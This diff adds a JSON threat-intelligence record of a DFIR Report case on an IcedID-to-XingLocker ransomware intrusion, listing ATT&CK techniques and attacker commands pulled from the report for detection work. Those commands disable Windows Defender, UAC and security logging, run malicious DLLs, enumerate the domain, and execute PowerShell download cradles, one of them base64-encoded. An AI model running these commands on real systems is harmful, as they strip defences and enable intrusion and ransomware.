@@ -1,0 +1,401 @@
+{
+ "id": "2021-10-18-dfir-report-icedid-to-xinglocker-ransomware-in-24-hours",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "IcedID to XingLocker Ransomware in 24 hours",
+ "url": "https://thedfirreport.com/2021/10/18/icedid-to-xinglocker-ransomware-in-24-hours/",
+ "published": "2021-10-18",
+ "summary": "Intro Towards the end of July, we observed an intrusion that began with IcedID malware and ended in XingLocker ransomware, a Mountlocker variant. XingLocker made its first appearance in early May of this year. The new group was featured in the AstroLocker ransomware blog, and it has been very active since then. In this intrusion, […]",
+ "techniques": [
+  "T1003",
+  "T1021.002",
+  "T1033",
+  "T1046",
+  "T1047",
+  "T1053",
+  "T1055",
+  "T1059.001",
+  "T1069.002",
+  "T1083",
+  "T1134",
+  "T1135",
+  "T1482",
+  "T1486",
+  "T1518.001",
+  "T1562.001"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Suspicious AdFind Execution – https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/win_susp_adfind.yml",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32.exe \"C:\\Users\\REDACTED\\AppData\\Local\\REDACTED\\ikaqkk.dll\",update /i:\"TimberMule\\license.dat\"",
+   "program": "rundll32.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "regsvr32 C:\\users\\public\\music\\kaslose64.dll",
+   "program": "regsvr32.exe",
+   "section": "Cobalt Strike Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg.exe ADD HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v EnableLUA /t REG_DWORD /d 0 /f",
+   "program": "reg.exe",
+   "section": "Killing multiple Services and Disabling Security Tools"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true",
+   "program": "powershell.exe",
+   "section": "Killing multiple Services and Disabling Security Tools"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe Uninstall-WindowsFeature -Name Windows-Defender",
+   "program": "powershell.exe",
+   "section": "Killing multiple Services and Disabling Security Tools"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v DisableAntiSpyware /t REG_DWORD /d 1 /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg delete \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\" /v \"DisableAntiVirus\" /t REG_DWORD /d \"1\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\MpEngine\" /v \"MpEnablePus\" /t REG_DWORD /d \"0\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v \"DisableBehaviorMonitoring\" /t REG_DWORD /d \"1\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v \"DisableIOAVProtection\" /t REG_DWORD /d \"1\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v \"DisableOnAccessProtection\" /t REG_DWORD /d \"1\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v \"DisableRealtimeMonitoring\" /t REG_DWORD /d \"1\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection\" /v \"DisableScanOnRealtimeEnable\" /t REG_DWORD /d \"1\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\Reporting\" /v \"DisableEnhancedNotifications\" /t REG_DWORD /d \"1\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\SpyNet\" /v \"DisableBlockAtFirstSeen\" /t REG_DWORD /d \"1\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\SpyNet\" /v \"SpynetReporting\" /t REG_DWORD /d \"0\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\Software\\Policies\\Microsoft\\Windows Defender\\SpyNet\" /v \"SubmitSamplesConsent\" /t REG_DWORD /d \"0\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\System\\CurrentControlSet\\Control\\WMI\\Autologger\\DefenderApiLogger\" /v \"Start\" /t REG_DWORD /d \"0\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\System\\CurrentControlSet\\Control\\WMI\\Autologger\\DefenderAuditLogger\" /v \"Start\" /t REG_DWORD /d \"0\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /Change /TN \"Microsoft\\Windows\\ExploitGuard\\ExploitGuard MDM policy Refresh\" /Disable",
+   "program": "schtasks.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /Change /TN \"Microsoft\\Windows\\Windows Defender\\Windows Defender Cache Maintenance\" /Disable",
+   "program": "schtasks.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /Change /TN \"Microsoft\\Windows\\Windows Defender\\Windows Defender Cleanup\" /Disable",
+   "program": "schtasks.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /Change /TN \"Microsoft\\Windows\\Windows Defender\\Windows Defender Scheduled Scan\" /Disable",
+   "program": "schtasks.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /Change /TN \"Microsoft\\Windows\\Windows Defender\\Windows Defender Verification\" /Disable",
+   "program": "schtasks.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg delete \"HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\StartupApproved\\Run\" /v \"Windows Defender\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg delete \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"Windows Defender\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg delete \"HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"WindowsDefender\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg delete \"HKCR\\*\\shellex\\ContextMenuHandlers\\EPP\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg delete \"HKCR\\Directory\\shellex\\ContextMenuHandlers\\EPP\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg delete \"HKCR\\Drive\\shellex\\ContextMenuHandlers\\EPP\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\System\\CurrentControlSet\\Services\\WdBoot\" /v \"Start\" /t REG_DWORD /d \"4\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\System\\CurrentControlSet\\Services\\WdFilter\" /v \"Start\" /t REG_DWORD /d \"4\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\System\\CurrentControlSet\\Services\\WdNisDrv\" /v \"Start\" /t REG_DWORD /d \"4\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\System\\CurrentControlSet\\Services\\WdNisSvc\" /v \"Start\" /t REG_DWORD /d \"4\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\System\\CurrentControlSet\\Services\\WinDefend\" /v \"Start\" /t REG_DWORD /d \"4\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKLM\\System\\CurrentControlSet\\Services\\SecurityHealthService\" /v \"Start\" /t REG_DWORD /d \"4\" /f",
+   "program": "reg.exe",
+   "section": "Disabling Windows Defender using multiple techniques"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "WMIC /Node:localhost /Namespace:\\\\root\\SecurityCenter2 Path AntiVirusProduct Get * /Format:List",
+   "program": "wmic.exe",
+   "section": "IcedID initial Environment Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net config workstation",
+   "program": "net.exe",
+   "section": "IcedID initial Environment Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "IcedID initial Environment Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view /all /domain",
+   "program": "net.exe",
+   "section": "IcedID initial Environment Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C ping -n 1<redacted>",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Cobalt Strike Beacon Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C ping -n 1 <redacted>",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Cobalt Strike Beacon Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C nltest /domain_trusts&nltest /dclist:&c:\\windows\\sysnative\\nltest /domain_trusts&c:\\windows\\sysnative\\nltest /dclist:",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike Beacon Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C netstat -a -n -p tcp | find \"ESTAB\"",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike Beacon Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net group \"domain Admins\" /DOMAIN",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike Beacon Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C net group \"Domain Computers\" /DOMAIN",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike Beacon Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C ipconfig /all",
+   "program": "cmd.exe",
+   "section": "Cobalt Strike Beacon Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -nop -exec bypass -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAGMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAyADcALgAwAC4AMAAuADEAOgAxADAAOQA2ADYALwAnACkAOwAgAEkAbgB2AG8AawBlAC0AUwBoAGEAcgBlAEYAaQBuAGQAZQByACAALQBDAGgAZQBjAGsAUwBoAGEAcgBlAEEAYwBjAGUAcwBzAA==",
+   "program": "powershell.exe",
+   "section": "Active Directory Domain Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:10966/'); Invoke-ShareFinder -CheckShareAccess",
+   "section": "Active Directory Domain Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://localhost:37923/'); Invoke-FindLocalAdminAccess -threads 50",
+   "section": "Active Directory Domain Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32 c:\\users\\public\\music\\update64.dll,start",
+   "program": "rundll32.exe",
+   "section": "Impact"
+  }
+ ]
+}
